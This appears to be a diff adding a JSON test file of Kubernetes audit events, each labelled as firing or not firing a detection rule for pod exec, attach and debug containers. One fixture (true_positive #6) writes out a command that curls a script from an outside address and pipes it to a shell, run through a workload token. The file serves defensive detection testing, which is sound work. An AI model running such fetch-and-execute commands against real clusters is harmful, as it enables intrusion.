@@ -1,0 +1,757 @@
+{
+ "automaton": {
+  "atoms": 7,
+  "classes": 16,
+  "fields": 5,
+  "states": 94,
+  "tests": 9
+ },
+ "automaton_sha256": "c664c70fc89d69945f5e5909f1d8c471b0af329d5d9881804594fe343b556403",
+ "digest": "7d983ec5245496db2a686696b043d776fd709961753e5a7133c230876f2c319d",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1609_kubernetes_pod_exec",
+ "rule_file": "detect/detections/T1609_kubernetes_pod_exec/rule.yml",
+ "rule_sha256": "0bfcb326fdc1c94aead36a4eaa3606dd8289138f0fe69e8f797fd21a01bac1a2",
+ "unicode": "15.1.0",
+ "witnesses": [
+  {
+   "event": {
+    "objectRef.resource": "pods",
+    "objectRef.subresource": "exec",
+    "stage": "responsestarted"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "objectRef.resource": "pod",
+    "objectRef.subresource": "exec",
+    "stage": "responsestarted"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "objectRef.resource": "pods",
+    "objectRef.subresource": "exec",
+    "stage": "ResponseStarted",
+    "user.username": "kubernetes-admin",
+    "verb": "get"
+   },
+   "fires": true,
+   "name": "behaviour kubectl exec over WebSocket #1"
+  },
+  {
+   "event": {
+    "objectRef.resource": "pods",
+    "objectRef.subresource": "exec",
+    "stage": "ResponseStarted",
+    "user.username": "system:serviceaccount:default:web",
+    "verb": "create"
+   },
+   "fires": true,
+   "name": "behaviour kubectl exec over SPDY, or attach #1"
+  },
+  {
+   "event": {
+    "objectRef.resource": "pods",
+    "objectRef.subresource": "attach",
+    "stage": "ResponseStarted",
+    "user.username": "dev-ops@example.com",
+    "verb": "get"
+   },
+   "fires": true,
+   "name": "behaviour kubectl exec over SPDY, or attach #2"
+  },
+  {
+   "event": {
+    "objectRef.resource": "pods",
+    "objectRef.subresource": "ephemeralcontainers",
+    "stage": "ResponseComplete",
+    "user.username": "kubernetes-admin",
+    "verb": "patch"
+   },
+   "fires": true,
+   "name": "behaviour An ephemeral debug container added to a running pod #1"
+  },
+  {
+   "event": {
+    "objectRef.resource": "Pods",
+    "objectRef.subresource": "EXEC",
+    "stage": "responsestarted",
+    "user.username": "dev-ops@example.com",
+    "verb": "GET"
+   },
+   "fires": true,
+   "name": "behaviour Resource, subresource, verb and stage in another letter case #1"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, id run in the pod by the cluster admin over WebSocket",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "c5490fba-7e70-4038-bd43-9cff454ddb97",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.431605Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.438326Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, id run in the pod by the cluster admin over SPDY",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b6908b23-0747-46cd-b916-ab89dcde10fa",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.524729Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.532711Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "create"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, id run in the pod with a service account's token",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "c40ccb12-1cba-41ba-828f-973964f328eb",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.722683Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.729057Z",
+    "user": {
+     "groups": [
+      "system:serviceaccounts",
+      "system:serviceaccounts:rasd-1a2b3c4d",
+      "system:authenticated"
+     ],
+     "username": "system:serviceaccount:rasd-1a2b3c4d:rasd-1a2b3c4d"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, an ephemeral debug container added to the pod",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "ca6d8afa-a643-4c1d-89d3-c69e90d0a02d",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "ephemeralcontainers"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.923505Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/ephemeralcontainers",
+    "responseStatus": {
+     "code": 200,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:47.929607Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "patch"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "_case": "kubectl attach to the main container of a pod",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000005",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "attach"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.431605Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/attach?container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.438326Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "_case": "a workload token starts a shell that fetches a script in a pod of another namespace",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000006",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "api-7d9f8",
+     "namespace": "payments",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.524729Z",
+    "requestURI": "/api/v1/namespaces/payments/pods/api-7d9f8/exec?command=sh&command=-c&command=curl+-s+http%3A%2F%2F203.0.113.9%2Fs.sh+%7C+sh&container=api&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "10.244.0.31"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.532711Z",
+    "user": {
+     "groups": [
+      "system:serviceaccounts",
+      "system:serviceaccounts:ci",
+      "system:authenticated"
+     ],
+     "username": "system:serviceaccount:ci:runner"
+    },
+    "userAgent": "python-requests/2.32.3",
+    "verb": "create"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "_case": "the WebSocket exec written before the stream opened (RequestReceived)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "c5490fba-7e70-4038-bd43-9cff454ddb97",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.431605Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "RequestReceived",
+    "stageTimestamp": "2026-12-16T19:06:47.431605Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "_case": "the WebSocket exec written again when the stream closed (ResponseComplete)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "c5490fba-7e70-4038-bd43-9cff454ddb97",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.431605Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:47.477598Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, the service account without the right refused over WebSocket (403)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "e4721863-5868-4210-9b1d-2fd213eceddc",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.874635Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 403,
+     "details": {
+      "kind": "pods",
+      "name": "rasd-1a2b3c4d"
+     },
+     "message": "pods \"rasd-1a2b3c4d\" is forbidden: User \"system:serviceaccount:rasd-1a2b3c4d:rasd-1a2b3c4d-denied\" cannot get resource \"pods/exec\" in API group \"\" in the namespace \"rasd-1a2b3c4d\"",
+     "metadata": {},
+     "reason": "Forbidden",
+     "status": "Failure"
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.874858Z",
+    "user": {
+     "groups": [
+      "system:serviceaccounts",
+      "system:serviceaccounts:rasd-1a2b3c4d",
+      "system:authenticated"
+     ],
+     "username": "system:serviceaccount:rasd-1a2b3c4d:rasd-1a2b3c4d-denied"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, the same refusal retried over SPDY (403)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "cbaec460-d117-4fa0-84ff-88b508a7bc35",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "exec"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.876975Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/exec?command=id&container=rasd-1a2b3c4d&stderr=true&stdout=true",
+    "responseStatus": {
+     "code": 403,
+     "details": {
+      "kind": "pods",
+      "name": "rasd-1a2b3c4d"
+     },
+     "message": "pods \"rasd-1a2b3c4d\" is forbidden: User \"system:serviceaccount:rasd-1a2b3c4d:rasd-1a2b3c4d-denied\" cannot create resource \"pods/exec\" in API group \"\" in the namespace \"rasd-1a2b3c4d\"",
+     "metadata": {},
+     "reason": "Forbidden",
+     "status": "Failure"
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.877174Z",
+    "user": {
+     "groups": [
+      "system:serviceaccounts",
+      "system:serviceaccounts:rasd-1a2b3c4d",
+      "system:authenticated"
+     ],
+     "username": "system:serviceaccount:rasd-1a2b3c4d:rasd-1a2b3c4d-denied"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "create"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "_case": "red: k8s_pod_exec emulation, the pod itself created (not a command in a running container)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "9ac38f52-d903-4f66-94fb-cde6329ac2ce",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:46.843142Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods?fieldManager=kubectl-run",
+    "responseStatus": {
+     "code": 201,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:46.849138Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "create"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "_case": "kubectl port-forward to a pod",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000016",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "portforward"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.431605Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/portforward?ports=8080",
+    "responseStatus": {
+     "code": 101,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseStarted",
+    "stageTimestamp": "2026-12-16T19:06:47.438326Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  },
+  {
+   "event": {
+    "_case": "a debug container refused",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000017",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "ephemeralcontainers"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.923505Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/ephemeralcontainers",
+    "responseStatus": {
+     "code": 403,
+     "details": {
+      "kind": "pods",
+      "name": "rasd-1a2b3c4d"
+     },
+     "message": "pods is forbidden",
+     "metadata": {},
+     "reason": "Forbidden",
+     "status": "Failure"
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:47.929607Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "patch"
+   },
+   "fires": false,
+   "name": "true_negative #7"
+  },
+  {
+   "event": {
+    "_case": "kubectl logs of a pod (pods/log, not a command)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000018",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "log"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.923505Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/log",
+    "responseStatus": {
+     "code": 200,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:47.929607Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": false,
+   "name": "true_negative #8"
+  },
+  {
+   "event": {
+    "_case": "the kubelet patches a pod's status (pods/status), every few seconds on a busy node",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "73cf48b0-0615-4285-9dc9-864dc97a1210",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "etcd-rasd-lab-control-plane",
+     "namespace": "kube-system",
+     "resource": "pods",
+     "subresource": "status"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:19:37.073545Z",
+    "requestURI": "/api/v1/namespaces/kube-system/pods/etcd-rasd-lab-control-plane/status",
+    "responseStatus": {
+     "code": 200,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.2"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:19:37.082371Z",
+    "user": {
+     "groups": [
+      "system:nodes",
+      "system:authenticated"
+     ],
+     "username": "system:node:rasd-lab-control-plane"
+    },
+    "userAgent": "kubelet/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "patch"
+   },
+   "fires": false,
+   "name": "true_negative #9"
+  },
+  {
+   "event": {
+    "_case": "a pod labelled (a patch of the pod itself, no subresource)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000019",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.923505Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d",
+    "responseStatus": {
+     "code": 200,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:47.929607Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "patch"
+   },
+   "fires": false,
+   "name": "true_negative #10"
+  },
+  {
+   "event": {
+    "_case": "a pod's ephemeral containers read (get, nothing added)",
+    "apiVersion": "audit.k8s.io/v1",
+    "auditID": "b7090000-0000-0000-0000-000000000020",
+    "kind": "Event",
+    "level": "Metadata",
+    "objectRef": {
+     "apiVersion": "v1",
+     "name": "rasd-1a2b3c4d",
+     "namespace": "rasd-1a2b3c4d",
+     "resource": "pods",
+     "subresource": "ephemeralcontainers"
+    },
+    "requestReceivedTimestamp": "2026-12-16T19:06:47.923505Z",
+    "requestURI": "/api/v1/namespaces/rasd-1a2b3c4d/pods/rasd-1a2b3c4d/ephemeralcontainers",
+    "responseStatus": {
+     "code": 200,
+     "metadata": {}
+    },
+    "sourceIPs": [
+     "172.18.0.1"
+    ],
+    "stage": "ResponseComplete",
+    "stageTimestamp": "2026-12-16T19:06:47.929607Z",
+    "user": {
+     "groups": [
+      "kubeadm:cluster-admins",
+      "system:authenticated"
+     ],
+     "username": "kubernetes-admin"
+    },
+    "userAgent": "kubectl/v1.37.0 (linux/amd64) kubernetes/f54c212",
+    "verb": "get"
+   },
+   "fires": false,
+   "name": "true_negative #11"
+  }
+ ]
+}
